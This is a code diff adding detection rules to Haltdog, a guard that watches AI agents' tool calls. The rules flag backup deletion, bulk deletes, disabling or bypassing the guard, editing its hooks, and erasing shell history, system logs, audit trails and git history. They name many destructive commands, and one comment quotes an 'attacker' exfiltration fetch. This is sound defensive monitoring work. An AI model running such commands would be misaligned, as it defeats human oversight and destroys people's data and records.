@@ -27,6 +27,7 @@ class Finding:
     category: str
     summary: str
     evidence: str
+    ask: bool = False  # a person may allow it (backups, tampering): the hook asks instead of refusing
 
 
 def _flat(args: Any) -> str:
@@ -1289,9 +1290,395 @@ def _dequoted(cmd: str) -> str:
     return _HOME_GUARD.sub("$HOME", out)
 
 
+# --- needs a person: backups, bulk deletes, going around the guard, erasing the record -------------------------
+# Sometimes routine (a retention policy, a test disk, a clean reinstall), so these ask a person rather than refuse:
+# `haltdog hook` answers "ask"; the proxy holds the call for Allow once, or blocks it when approvals are off. Either
+# way nothing runs until a person says yes. Every pattern starts at a fixed word and the parts of one command are
+# searched one after another (_Ordered, _SegAll), so a long hostile command stays linear.
+class _Unless:
+    """A pattern that does not count when another is in the same command (a dry run, a read-only report)."""
+
+    def __init__(self, rx: Any, unless: str) -> None:
+        self.rx, self.unless = rx, re.compile(unless)
+
+    def search(self, text: str) -> re.Match[str] | None:
+        m = self.rx.search(text)
+        return None if m is None or self.unless.search(text) else m
+
+
+class _SegAll:
+    """Parts that must all appear, in any order, inside one shell segment."""
+
+    def __init__(self, sep: str, *parts: str, flags: int = 0) -> None:
+        self.sep = re.compile(sep)
+        self.parts = [re.compile(p, flags) for p in parts]
+
+    def search(self, text: str) -> re.Match[str] | None:
+        if any(p.search(text) is None for p in self.parts):
+            return None
+        for seg in self.sep.split(text):
+            found = [p.search(seg) for p in self.parts]
+            if all(found):
+                return found[0]
+        return None
+
+
+_CMD_SEG = r"\n|;|&&|\|\|"  # one command with its pipes: `pgrep haltdog | xargs kill` is one thing to do
+
+_BACKUP_PATTERNS: list[tuple[Any, str]] = [
+    (_Ordered(_SEG, r"\baws\s", r"(?<!\S)(?:ec2\s+delete-(?:snapshot|volume)|rds\s+delete-db-(?:cluster-)?snapshot"
+              r"|rds\s+delete-db-(?:instance|cluster)-automated-backup|backup\s+delete-(?:recovery-point|backup-vault)"
+              r"|dynamodb\s+delete-backup|efs\s+delete-file-system|glacier\s+delete-(?:archive|vault)"
+              r"|lightsail\s+delete-(?:instance|disk)-snapshot|redshift\s+delete-cluster-snapshot"
+              r"|elasticache\s+delete-snapshot|fsx\s+delete-(?:backup|file-system)|docdb\s+delete-db-cluster-snapshot)\b"),
+     "deletes a cloud backup, snapshot or disk"),
+    (_Ordered(_SEG, r"\bgcloud\s", r"(?<!\S)(?:sql\s+backups|compute\s+(?:snapshots|disks)|filestore\s+(?:backups|instances)"
+              r"|firestore\s+backups|spanner\s+backups|bigtable\s+backups|backup-dr\s+[\w-]+)\s+delete\b"),
+     "deletes a cloud backup, snapshot or disk"),
+    (re.compile(r"\baz\s+(?:snapshot|disk|backup\s+vault|sql\s+db\s+ltr-backup|netappfiles\s+snapshot)\s+delete\b"),
+     "deletes a cloud backup, snapshot or disk"),
+    (_Ordered(_SEG, r"\baz\s+backup\s+protection\s+disable\b", r"--delete-backup-data(?:[= ](?:true|yes))?(?:\s|$)"),
+     "deletes a cloud backup, snapshot or disk"),
+    (re.compile(r"\bdoctl\s+compute\s+(?:snapshot|volume)\s+(?:delete|rm|d)\b|\bhcloud\s+(?:volume|image)\s+delete\b"
+                r"|\blinode-cli\s+(?:volumes|images)\s+(?:delete|rm)\b|\bscw\s+instance\s+(?:snapshot|volume)\s+delete\b"),
+     "deletes a cloud backup, snapshot or disk"),
+    (re.compile(r"\bfly(?:ctl)?\s+volumes?\s+(?:delete|rm|snapshots?\s+delete)\b|\brailway\s+volume\s+(?:delete|rm|remove)\b"
+                r"|\bheroku\s+(?:pg:backups:(?:delete|destroy)|addons:destroy)\b"),
+     "deletes a hosted database volume or its backups"),
+    # the same through a hosting API called directly (Railway's GraphQL volume mutations)
+    (re.compile(r"\bvolume(?:Instance)?(?:Backup)?(?:Schedule)?Delete\b"), "deletes a hosted volume or its backups"),
+    (re.compile(r"\bsupabase\s+(?:projects|branches)\s+delete\b|\bneonctl\s+(?:projects?|branch(?:es)?)\s+delete\b"
+                r"|\bpscale\s+(?:database|branch|backup)\s+delete\b|\bturso\s+db\s+destroy\b"
+                r"|\batlas\s+(?:clusters|backups\s+snapshots)\s+delete\b"), "deletes a hosted database or its backups"),
+    (re.compile(r"\bdocker\s+volume\s+rm\b"), "deletes a Docker volume (its data)"),
+    (_Ordered(_SEG, r"\bkubectl\s", r"(?<!\S)delete\s+(?:volumesnapshots?|vs)(?:\s|$)"), "deletes Kubernetes volume snapshots"),
+    (re.compile(r"\bvelero\s+(?:backup|schedule)\s+delete\b"), "deletes Kubernetes backups"),
+    (_Ordered(_SEG, r"\brestic\s", r"(?<!\S)forget(?:\s|$)"), "deletes backup snapshots"),
+    (_Ordered(_SEG, r"\bborg\s", r"(?<!\S)(?:delete|prune)(?:\s|$)"), "deletes backup archives"),
+    (_Ordered(_SEG, r"\brclone\s", r"(?<!\S)purge(?:\s|$)"), "deletes a whole backup folder"),
+    (re.compile(r"\bkopia\s+snapshot\s+(?:delete|rm)\b|\bduplicity\s+(?:remove-older-than|remove-all-but-n-full"
+                r"|remove-all-inc-of-but-n-full)\b"), "deletes backup snapshots"),
+    (re.compile(r"\bzfs\s+destroy\b|\bbtrfs\s+subvolume\s+delete\b|\blvremove\b|\btmutil\s+deletelocalsnapshots\b"),
+     "destroys a volume or snapshot"),
+    (re.compile(r"\bfirebase\s+database:remove\b"), "deletes Firebase data"),
+]
+_BACKUP_PATH = re.compile(r"(?i)(?:^|/)\.?(?:backups?|snapshots?)(?:[-_.][^/]*)?(?:/|$)")
+_GIT_DIR = re.compile(r"(?:^|/)\.git/?$")
+
+
+def _rm_backup(cmd: str) -> str | None:
+    """The target of an `rm -r` that deletes a backups or snapshots folder, or a repository's .git (its history)."""
+    if _RM.search(cmd) is None:
+        return None
+    for segment in re.split(r"&&|\|\||;|\n", cmd):
+        m = _RM.search(segment)
+        if not m or segment[:m.start()].rstrip().endswith("git"):
+            continue
+        if not re.search(r"(?:^|\s)(?:-[A-Za-z]*[rR]|--recursive\b)", m.group(1) or ""):
+            continue
+        for t in m.group(2).strip().split()[:64]:
+            t = t.replace('"', "").replace("'", "").strip("()`;")
+            last = t.rstrip("/*").rsplit("/", 1)[-1].lower()
+            if _GIT_DIR.search(t) or (_BACKUP_PATH.search(t) and (last not in _SCRATCH or _BACKUP_PATH.search(last))):
+                return t
+    return None
+
+
+_SCRATCH = {"tmp", "temp", ".tmp", "cache", ".cache", "caches"}  # /Volumes/Backup/tmp is scratch space, not a backup
+
+
+# Deleting many things in one call: Gmail's batchDelete, delete_all_*, a delete tool given dozens of ids
+_BULK_DELETE_NAME = re.compile(
+    r"(?i)(?:batch|bulk|mass)[_\-.]?(?:delete|remove|trash|purge|destroy|erase|wipe)"
+    r"|(?:delete|trash|purge|destroy|erase|wipe)[_\-.]?(?:all|many|multiple|everything)(?![a-z])"
+    r"|empty[_\-.]?(?:trash|bin|recycle)")
+_DELETE_NAME = re.compile(r"(?i)delete|trash|purge|destroy|erase|wipe")
+_BULK_URL = re.compile(r"(?i)[/:](?:batch[_-]?delete|bulk[_-]?delete|delete[_-]?many|delete[_-]?all|empty[_-]?trash)\b")
+_BULK_ITEMS = 10
+
+
+def _longest_list(args: Any, depth: int = 0) -> int:
+    if isinstance(args, str) and depth == 0:
+        try:
+            args = parse_args(args)
+        except ValueError:
+            return 0
+    if isinstance(args, list):
+        return max([len(args)] + ([_longest_list(v, depth + 1) for v in args[:50]] if depth < 3 else []))
+    if isinstance(args, dict) and depth < 3:
+        return max([0] + [_longest_list(v, depth + 1) for v in list(args.values())[:50]])
+    return 0
+
+
+def _bulk_delete(name: str, args: Any, cmd: str) -> str | None:
+    n = name or ""
+    if not _READ_ONLY_NAME.search(n):
+        if _BULK_DELETE_NAME.search(n):
+            return f"Deletes in bulk with `{name}`"
+        if _DELETE_NAME.search(n):
+            count = _longest_list(args)
+            if count >= _BULK_ITEMS:
+                return f"Deletes {count} items at once with `{name}`"
+    if "://" in cmd and _BULK_URL.search(cmd):
+        return "Calls a bulk delete API"
+    return None
+
+
+# Going around the guard: stopping or uninstalling Haltdog, pointing the agent straight at the provider,
+# taking Haltdog out of a tool's hooks, or changing Haltdog through its own API (only a person may resume a
+# task or loosen a setting).
+_TAMPER_PATTERNS: list[tuple[Any, str]] = [
+    (_Ordered(_SEG, r"(?i)\b(?:pkill|killall|kill|taskkill(?:\.exe)?|tskill|Stop-Process)\b", r"(?i)haltdog"),
+     "stops Haltdog, the guard watching this agent"),
+    (_Ordered(_CMD_SEG, r"(?i)\b(?:pgrep|pidof|ps|Get-Process)\b", r"(?i)haltdog",
+              r"(?i)\|\s*(?:sudo\s+)?(?:xargs\s+(?:-\S+\s+)*(?:sudo\s+)?kill|Stop-Process)\b"),
+     "stops Haltdog, the guard watching this agent"),
+    (_Ordered(_SEG, r"(?i)\bdocker(?:\s+container)?\s+(?:stop|kill|rm|pause|update)\b", r"(?i)haltdog"),
+     "stops Haltdog's container"),
+    (_SegAll(_SEG, r"(?i)\bdocker(?:-compose|\s+compose)\b", r"(?i)(?<!\S)(?:stop|down|kill|rm|pause)(?:\s|$)",
+             r"(?i)haltdog"), "stops Haltdog's container"),
+    (_SegAll(_SEG, r"(?i)\b(?:systemctl|launchctl|service|sc(?:\.exe)?|rc-service|supervisorctl|pm2|nssm)\s",
+             r"(?i)(?<!\S)(?:stop|disable|kill|mask|unload|bootout|remove|delete)(?:\s|$)", r"(?i)haltdog"),
+     "stops or disables the Haltdog service"),
+    (_SegAll(_SEG, r"(?i)\bbrew\s+services\s+(?:stop|kill)\b", r"(?i)haltdog"), "stops the Haltdog service"),
+    (_SegAll(_SEG, r"(?i)\bkubectl\s", r"(?i)(?<!\S)(?:delete|scale)(?:\s|$)", r"(?i)haltdog"),
+     "removes or scales down Haltdog"),
+    (_Ordered(_SEG, r"(?i)\b(?:pip3?|pipx|uv|npm|pnpm|yarn|bun|brew|winget|choco|scoop|apt(?:-get)?|dnf|yum)\s",
+              r"(?i)(?<!\S)(?:uninstall|remove|rm|un|erase|purge)\s", r"(?i)\bhaltdog\b"), "uninstalls Haltdog"),
+]
+_BASE_VARS = r"(?:ANTHROPIC_BASE_URL|OPENAI_BASE_URL|OPENAI_API_BASE|GOOGLE_GEMINI_BASE_URL|GEMINI_BASE_URL)"
+_PROVIDER_URL = r"https?://(?:api\.anthropic\.com|api\.openai\.com|generativelanguage\.googleapis\.com)"
+_BYPASS_PATTERNS: list[tuple[Any, str]] = [
+    (_Ordered(_SEG, r"(?:^|[\s(])unset\s", r"\b" + _BASE_VARS + r"\b"), "unsets the variable that sends it through Haltdog"),
+    (_Ordered(_SEG, r"\benv\s", r"(?<!\S)-u\s*" + _BASE_VARS + r"\b"), "unsets the variable that sends it through Haltdog"),
+    (re.compile(r"(?:^|[\n;&|(]\s*|\bexport\s+|\bdeclare\s+-x\s+|\benv\s+)" + _BASE_VARS
+                + r"=[\"']?(?:" + _PROVIDER_URL + r"|[\"']{0,2}(?=[\s;&|)]|$))"),
+     "points the agent straight at the provider, around Haltdog"),
+    (re.compile(r"(?i)\bRemove-Item\s+(?:-Path\s+)?['\"]?Env:\\?" + _BASE_VARS + r"\b|\$env:" + _BASE_VARS
+                + r"\s*=\s*(?:\$null|[\"']{2}|[\"']" + _PROVIDER_URL + r")"),
+     "points the agent straight at the provider, around Haltdog"),
+]
+# Haltdog's own routes that change it (any host: it may run on another machine of the network)
+_HD_API = re.compile(r"(?i)/api/v1/(?:sessions/[^/\s\"']{1,200}/(?:resume|pause)|agents/[^/\s\"']{1,200}/(?:config|pause|resume)"
+                     r"|rules/|mode\b|panic\b|settings\b|projects/|approvals/|signals/[^/\s\"']{1,200}/feedback)")
+_HTTP_WRITE = re.compile(r"(?i)(?:-X\s*|--request[= ]\s*|-Method\s+)['\"]?(?:POST|PUT|PATCH|DELETE)\b"
+                         r"|(?<!\S)(?:-d|--data(?:-[a-z]+)?|--json|-F|--form|--post-data|--body-data)(?=[\s=]|$)"
+                         r"|\bhttps?\s+(?:POST|PUT|PATCH|DELETE)\b|\.(?:post|put|patch|delete)\(")
+_METHOD_ARG = re.compile(r"(?i)[\"']?method[\"']?\s*[:=]\s*[\"'](?:POST|PUT|PATCH|DELETE)[\"']")
+
+
+def _haltdog_api_write(name: str, cmd: str, flat: str) -> bool:
+    """A request that changes Haltdog itself through its own API: resuming a task, loosening a setting,
+    allowing a held call. Reading it (GET) is fine."""
+    if _HD_API.search(cmd):
+        for seg in re.split(_CMD_SEG, cmd):
+            if _HD_API.search(seg) and _HTTP_WRITE.search(seg):
+                return True
+    return bool(_NET_TOOL_NAME.search(name or "") and _HD_API.search(flat) and _METHOD_ARG.search(flat))
+
+
+# Files that hold the guard itself: the hooks that run `haltdog hook`, and Haltdog's settings and records
+_GUARD_FILE = (r"(?:\.claude/settings(?:\.local)?\.json|\.cursor/hooks\.json|\.copilot/hooks/[\w.-]{1,100}\.json"
+               r"|\.github/hooks/[\w.-]{1,100}\.json|\.codex/hooks\.json|\.haltdog\b|haltdog\.ya?ml\b|haltdog\.db\b)")
+_GUARD_FILE_RX = re.compile(_GUARD_FILE)
+_OWN_FILE = re.compile(r"(?:^|/)\.haltdog(?:/|$)|(?:^|/)haltdog\.ya?ml$|haltdog\.db$")
+
+
+def is_guard_file(path: str) -> bool:
+    """A tool's hooks file (where `haltdog hook` is registered) or Haltdog's own settings and records."""
+    return bool(_GUARD_FILE_RX.search((path or "").replace("\\", "/")))
+_GUARD_FILE_PATTERNS: list[tuple[Any, str]] = [
+    (_SegAll(_SEG, r"(?i)(?<![\w-])(?:rm|mv|cp|truncate|shred|unlink|srm|tee|install|ln|Remove-Item|Clear-Content"
+             r"|Set-Content|Out-File|Copy-Item|Move-Item|del|erase)\s|\bsed\s+(?:-\w+\s+)*?-[a-zA-Z]*i|\bsed\s+--in-place"
+             r"|\bperl\s+-[a-zA-Z]*i|(?<![<&\d>])>", _GUARD_FILE),
+     "changes or removes Haltdog's hooks, settings or records"),
+    (_SegAll(_SEG, r"(?i)\bsqlite3\s", r"(?i)haltdog[\w.-]{0,100}\.db\b",
+             r"(?i)\b(?:delete|drop|update|insert|replace|vacuum)\b"), "edits Haltdog's own records"),
+]
+
+
+def _guard_patch(patch: str) -> Finding | None:
+    """A Codex patch that deletes a hooks file, rewrites Haltdog's settings or takes Haltdog out of a hook."""
+    path, removed, added = "", False, False
+
+    def verdict() -> Finding | None:
+        if path and removed and not added:
+            return Finding("X10", "guard_tamper", f"Takes Haltdog out of `{path}` (the hooks that check this agent)",
+                           path, ask=True)
+        return None
+
+    for line in patch.splitlines()[:20_000]:
+        m = _PATCH_FILE.match(line)
+        if m:
+            hit = verdict()
+            if hit:
+                return hit
+            kind, target = m.group(1), m.group(2).replace("\\", "/")
+            path, removed, added = "", False, False
+            if not _GUARD_FILE_RX.search(target):
+                continue
+            if _OWN_FILE.search(target) or kind == "Delete":
+                return Finding("X10", "guard_tamper", f"Changes or deletes `{target}`, part of the guard", target,
+                               ask=True)
+            path = target
+        elif path and line.startswith("-") and "haltdog" in line.lower():
+            removed = True
+        elif path and line.startswith("+") and "haltdog" in line.lower():
+            added = True
+    return verdict()
+
+
+def _guard_edit(name: str, args: Any) -> Finding | None:
+    """A file edit that rewrites Haltdog's own settings or records, or takes Haltdog out of a tool's hooks.
+
+    A whole new hooks file is checked by `haltdog hook`, which can read what the file held before."""
+    if isinstance(args, str):
+        try:
+            args = parse_args(args)
+        except ValueError:
+            return None
+    patch = codex_patch(args)
+    if patch is None and isinstance(args, dict):
+        given = next((args[k] for k in ("input", "patch") if isinstance(args.get(k), str)), "")
+        patch = given if given.lstrip().startswith("*** Begin Patch") else None
+    if patch is not None:
+        return _guard_patch(patch)
+    if not isinstance(args, dict):
+        return None
+    path = next((args[k] for k in _PATH_KEYS if isinstance(args.get(k), str) and args[k].strip()), "")
+    norm = path.replace("\\", "/")
+    if not path or not _GUARD_FILE_RX.search(norm):
+        return None
+    if _OWN_FILE.search(norm):
+        return Finding("X10", "guard_tamper", f"Rewrites `{path}`, Haltdog's own settings or records", path, ask=True)
+    old: list[str] = []
+    new: list[str] = []
+    for edit in [args] + [e for e in args.get("edits") or [] if isinstance(e, dict)]:
+        for key, into in (("new_string", new), ("new_str", new), ("old_string", old), ("old_str", old)):
+            if isinstance(edit.get(key), str):
+                into.append(edit[key])
+    if any("haltdog" in o.lower() for o in old) and not any("haltdog" in n.lower() for n in new):
+        return Finding("X10", "guard_tamper", f"Takes Haltdog out of `{path}` (the hooks that check this agent)", path,
+                       ask=True)
+    return None
+
+
+# Erasing the record: shell history, system and audit logs, git's history, Haltdog's own records
+_HISTORY_FILE = r"(?:\.[a-z]{1,20}_history|fish_history|ConsoleHost_history\.txt|\.lesshst)\b"
+_LOG_TAMPER_PATTERNS: list[tuple[Any, str]] = [
+    (re.compile(r"(?:^|[\s;&|(])history\s+(?:-c\b|-d\s)|\bhistory\s+(?:clear|delete)\b"
+                r"|(?:^|[;&|(]\s*)(?i:Clear-History)\b"), "clears the shell history"),
+    (re.compile(r"\bHISTFILE=(?:/dev/null|[\"']{2}|(?=[\s;&|)]|$))|\bHIST(?:FILE)?SIZE=0\b|\bset\s+\+o\s+history\b"),
+     "turns off the shell history"),
+    (_Ordered(_SEG, r"(?:^|[\s(])unset\s", r"\bHISTFILE\b"), "turns off the shell history"),
+    (_SegAll(_SEG, r"(?i)(?<![\w-])(?:rm|shred|truncate|unlink|srm|wipe|Remove-Item|Clear-Content|del|erase)\s",
+             _HISTORY_FILE), "erases the shell history"),
+    (re.compile(r"(?<![<&\d>])>>?\s*[\"']?[^\s;&|\"'<>]{0,300}?" + _HISTORY_FILE), "erases the shell history"),
+    (_SegAll(_SEG, r"\bln\s+-\w*s", r"/dev/null", _HISTORY_FILE), "erases the shell history"),
+    (_SegAll(_SEG, r"(?i)\b(?:Remove-Item|Clear-Content|del|rm)\s", r"(?i)HistorySavePath|ConsoleHost_history"),
+     "erases the PowerShell history"),
+    (_Ordered(_SEG, r"(?i)\bSet-PSReadLineOption\b", r"(?i)-HistorySaveStyle\s+SaveNothing"),
+     "turns off the PowerShell history"),
+    (_SegAll(_SEG, r"(?<![\w-])(?:rm|shred|truncate|unlink|srm)\s", r"(?:^|[\s\"'=])(?:/private)?/var/log(?:/|\s|$|[\"'])"),
+     "deletes system logs"),
+    (re.compile(r"(?<![<&\d>])>(?!>)\s*[\"']?(?:/private)?/var/log/"), "erases a system log"),
+    (_Ordered(_SEG, r"\bjournalctl\s",
+              r"--vacuum-(?:time[= ]\d+(?:s|sec|m|min)?|size[= ]\d+[KkBb]?|files[= ][01])(?=\s|$)"),
+     "deletes the system journal"),
+    (re.compile(r"(?i)\bwevtutil(?:\.exe)?\s+(?:cl|clear-log)\b|\b(?:Clear|Remove)-EventLog\b"
+                r"|\bauditpol(?:\.exe)?\s+/(?:clear|remove)\b|\bfsutil(?:\.exe)?\s+usn\s+deletejournal\b"),
+     "clears Windows event or audit logs"),
+    (re.compile(r"\bauditctl\s+(?:-D\b|-e\s*0\b)|(?:^|[;&|(]\s*|\bsudo\s+)log\s+erase\b"), "turns off or erases the audit log"),
+    (_SegAll(_SEG, r"\b(?:systemctl|service|launchctl|rc-service)\s",
+             r"(?<!\S)(?:stop|disable|mask|kill|unload|bootout)(?:\s|$)",
+             r"\b(?:auditd|rsyslog|syslog-ng|systemd-journald|syslogd)\b"), "stops system logging"),
+    (_Ordered(_SEG, r"\baws\s", r"(?<!\S)cloudtrail\s+(?:stop-logging|delete-trail)\b"), "turns off cloud audit logs"),
+    (_Ordered(_SEG, r"\bgcloud\s", r"(?<!\S)logging\s+(?:logs|sinks|buckets)\s+delete\b"), "deletes cloud audit logs"),
+    (re.compile(r"\baz\s+monitor\s+(?:diagnostic-settings|log-analytics\s+workspace)\s+delete\b"), "deletes cloud audit logs"),
+    (_Ordered(_SEG, r"\bgit\s", r"(?<!\S)reflog\s+expire\b", r"--expire(?:-unreachable)?=(?:now|all|0)\b"),
+     "erases git's record of earlier commits (the reflog)"),
+    (_Unless(_Ordered(_SEG, r"\bgit\s", r"(?<!\S)filter-(?:branch|repo)\b"), r"(?<!\S)--(?:analyze|dry-run)\b"),
+     "rewrites the whole git history"),
+]
+
+# Computer use (an agent driving a desktop): what it types is checked like a command, and the keys that delete
+# for good (Shift+Delete in Explorer, Cmd+Shift+Delete empties the Trash) ask a person.
+_COMPUTER_NAME = re.compile(r"(?i)^(?:computer|computer_use|computer_use_preview|computer_call)$"
+                            r"|(?:^|[_\-.])(?:computer|keyboard|type_text|send_keys|xdotool)$")
+_KEY_ALIASES = {"command": "cmd", "super": "cmd", "meta": "cmd", "win": "cmd", "option": "alt", "opt": "alt",
+                "control": "ctrl", "del": "delete", "back_space": "backspace"}
+
+
+def _typed(name: str, args: Any) -> tuple[str, str] | None:
+    """For a computer-use call: ("type", text) or ("key", "cmd+shift+backspace"), else None."""
+    if not _COMPUTER_NAME.search(name or ""):
+        return None
+    if isinstance(args, str):
+        try:
+            args = parse_args(args)
+        except ValueError:
+            return None
+    if not isinstance(args, dict):
+        return None
+    act = args.get("action")
+    kind, data = (str(act.get("type") or ""), act) if isinstance(act, dict) else (str(act or ""), args)
+    kind = kind.lower()
+    if kind in ("type", "type_text", "typing"):
+        text = data.get("text")
+        return ("type", text) if isinstance(text, str) else None
+    if kind in ("key", "keypress", "key_press", "hotkey", "keys"):
+        keys = data.get("text") if isinstance(data.get("text"), str) else data.get("keys")
+        if isinstance(keys, list):
+            keys = "+".join(str(k) for k in keys[:10])
+        return ("key", keys) if isinstance(keys, str) else None
+    return None
+
+
+def _deletes_for_good(combo: str) -> bool:
+    keys = {_KEY_ALIASES.get(k, k) for k in re.split(r"[+\s-]+", combo.strip().lower()[:100]) if k}
+    if keys == {"shift", "delete"}:
+        return True  # Windows: delete without the Recycle Bin
+    return {"cmd", "shift"} <= keys and bool(keys & {"backspace", "delete"}) and keys <= {"cmd", "shift", "alt",
+                                                                                           "backspace", "delete"}
+
+
+def _needs_person(name: str, args: Any, cmd: str, flat: str) -> list[Finding]:
+    """The checks above, in the order a person should hear about them."""
+    found: list[Finding] = []
+
+    def add(rule_id: str, category: str, summary: str, ev: str) -> None:
+        if not any(f.category == category for f in found):
+            found.append(Finding(rule_id, category, summary[0].upper() + summary[1:], ev[:300], ask=True))
+
+    dry = "--dry-run" in cmd
+    for rx, why in _BACKUP_PATTERNS:
+        if not dry and rx.search(cmd):
+            add("X04", "backups", why, cmd)
+    target = _rm_backup(cmd)
+    if target:
+        what = "a repository's whole history" if _GIT_DIR.search(target) else "a backups or snapshots folder"
+        add("X04", "backups", f"Recursive delete of `{target}`, {what}", cmd)
+    bulk = _bulk_delete(name, args, cmd)
+    if bulk:
+        add("X04", "bulk_delete", bulk, f"{name} {flat}")
+    for rx, why in _TAMPER_PATTERNS + _BYPASS_PATTERNS + _GUARD_FILE_PATTERNS:
+        if rx.search(cmd):
+            add("X10", "guard_tamper", why, cmd)
+    if _haltdog_api_write(name, cmd, flat):
+        add("X10", "guard_tamper", "changes Haltdog through its own API (resume, settings or approvals)", cmd)
+    what_if = "-whatif" in cmd.lower()  # PowerShell's dry run
+    for rx, why in _LOG_TAMPER_PATTERNS:
+        if not what_if and rx.search(cmd):
+            add("X10", "log_tamper", why, cmd)
+    return found
+
+
 def check_tool_call(name: str, args: Any, *, allowed_domains: set[str] | None = None) -> list[Finding]:
+    if is_file_edit(name) or codex_patch(args) is not None:
+        edited = _guard_edit(name, args)
+        return [edited] if edited else []
     found = _check_tool_call(name, args, allowed_domains=allowed_domains)
-    if found or is_file_edit(name) or codex_patch(args) is not None:
+    if found:
         return found
     cmd = command_text(name, args)
     plain = _dequoted(cmd) if cmd else ""
@@ -1303,6 +1690,15 @@ def check_tool_call(name: str, args: Any, *, allowed_domains: set[str] | None = 
 def _check_tool_call(name: str, args: Any, *, allowed_domains: set[str] | None = None) -> list[Finding]:
     if is_file_edit(name) or codex_patch(args) is not None:
         return []
+    typed = _typed(name, args)
+    if typed is not None:
+        kind, text = typed
+        if kind == "key":
+            return [Finding("X04", "destructive_fs", f"Presses {text}, which deletes for good (no Trash)", text,
+                            ask=True)] if _deletes_for_good(text) else []
+        return [Finding(f.rule_id, f.category, f"Types a command into the screen ({f.summary[0].lower()}{f.summary[1:]})",
+                        f.evidence, f.ask) for f in check_tool_call("Bash", {"command": text},
+                                                                    allowed_domains=allowed_domains)]
     allowed = DEFAULT_ALLOWED_DOMAINS | (allowed_domains or set())
     flat = _flat(args)
     cmd = command_text(name, args) or flat
@@ -1375,6 +1771,9 @@ def _check_tool_call(name: str, args: Any, *, allowed_domains: set[str] | None =
     # pipe to shell
     if _pipes_download_to_shell(cmd):
         add("X04", "remote_exec", "Downloads a script and pipes it straight into a shell", cmd)
+
+    # backups, bulk deletes, the guard itself and the record: a person may allow these
+    found.extend(_needs_person(name, args, cmd, flat))
 
     # exfiltration: sending secrets or secret files to the network, from a shell command or a fetch, HTTP or
     # browser tool (a prompt injection's favourite: "fetch https://attacker/?k=<the key>")
